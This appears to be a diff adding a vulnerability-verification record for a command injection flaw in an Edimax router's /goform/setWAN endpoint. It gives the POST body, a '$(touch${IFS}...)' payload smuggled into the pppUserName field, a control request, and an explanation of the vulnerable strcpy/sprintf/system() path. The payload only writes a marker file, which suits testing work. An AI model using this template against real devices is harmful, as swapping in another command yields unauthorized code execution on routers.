@@ -1,0 +1,3 @@
+{
+  "content": "{\n  \"method\": \"POST\",\n  \"path\": \"/goform/setWAN\",\n  \"body_template\": \"wanMode=2&pppUserName={payload}\",\n  \"payload_kind\": \"command_substitution\",\n  \"payload_length\": 47,\n  \"payload\": \"$(touch${IFS}/tmp/edimax_cve_2026_12807_marker)\",\n  \"control_body\": \"wanMode=2&pppUserName=safe_control_user\",\n  \"markers\": [\n    \"/tmp/edimax_cve_2026_12807_marker\"\n  ],\n  \"expected\": \"marker\",\n  \"confidence\": \"high\",\n  \"reason\": \"wanMode=2 reaches the pppUserName branch, where strcpy copies the supplied value and sprintf builds \\\"echo %s > /tmp/UserName\\\" before system(). A command substitution in pppUserName executes touch on the marker path; the control uses the same selector with a benign username.\"\n}"
+}
